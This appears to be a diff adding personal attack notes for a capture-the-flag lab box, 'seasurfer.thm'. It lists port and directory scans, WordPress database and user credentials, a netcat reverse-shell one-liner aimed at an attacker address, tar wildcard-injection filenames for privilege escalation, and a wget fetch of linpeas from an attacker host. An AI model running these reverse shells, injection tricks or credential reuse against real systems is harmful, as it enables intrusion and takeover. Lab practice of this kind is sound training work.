@@ -1,0 +1,81 @@
+sudo nmap -A -p- -T4 -v 10.10.204.207
+gobuster -u /usr/share/seclists/Discovery/Web-Content/common.txt dir -u http://10.10.204.207/
+echo "10.10.204.207 seasurfer.thm" | sudo tee -a /etc/hosts 
+
+
+<iframe height="2000" width="800" src=http://10.10.>
+
+www-data exploit php code injection iframe exploit yields wp-config.php
+
+Server: localhost
+Username: wordpressuser
+Database: wordpress
+Password: coolDataTablesMan
+
+kyle password hash: $P$BuCryp52DAdCRIcLrT9vrFNb0vPcyi/
+kyle: jenny4ever
+
+Next Session:
+1. Append "C:\Windows\System32\Drivers\etc\hosts" 
+  with the following IPv4 Addresses/DNS Resolvable Host-Names:
+       10.10.204.207 seasurfer.thm
+       10.10.204.207 internal.seasurfer.thm
+2. Login to (a.) 'http://seasurfer.thm/admin/' (kyle,jenny4ever) 
+            (b.) 'http://seasurfer.thm/adminer/' (wordpressuser,coolDataTablesMan)
+ 
+
+Attempted php 404 injection for reverse shell 
+
+https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php
+
+Stabilize www-data shell in kali linux...
+---------------------------------- www-data pty shell stabilized ----------------
+www-data@seasurfer:/var/www/internal/maintenance/$ cat backup.sh
+
+#!/bin/bash
+
+# Brandon complained about losing _one_ receipt when we had 5 minutes of downtime, set this to run every minute now >:D
+# Still need to come up with a better backup system, perhaps a cloud provider?
+
+cd /var/www/internal/invoices
+tar -zcf /home/kyle/backups/invoices.tgz *
+
+---------------------------------------------------------------------------------
+
+kyle@seasurfer:$
+
+nc -nlvp {port in [4445]}
+
+URL: https://blog.gregscharf.com/2021/03/22/tar-in-cronjob-to-privilege-escalation/
+
+echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1| nc <Attacker_IPv4_Address> <port in [1234,4444]> >/tmp/f" > shell.sh
+echo "" > "--checkpoint-action=exec=sh shell.sh"
+echo "" > --checkpoint=1
+
+$id
+$ python3 -c 'import pty; pty.spawn("/bin/bash");'
+
+kyle@seasurfer:/var/www/internal/invoice$ export TERM=xterm;clear;
+^Z
+stty raw -echo;fg
+
+cd /tmp;clear;
+
+Attack VM: cp /root/Desktop/linpeas.sh
+           python3 -m http.server 80
+           wget http://<AttackBoxIPv4>/linpeas.sh
+           chmod 777 linpeas.sh; clear;
+
+URL: https://book.hacktricks.xyz/linux-hardening/privilege-escalation#reusing-sudo-tokens
+
+
+ 
+
+
+
+
+
+
+
+
+
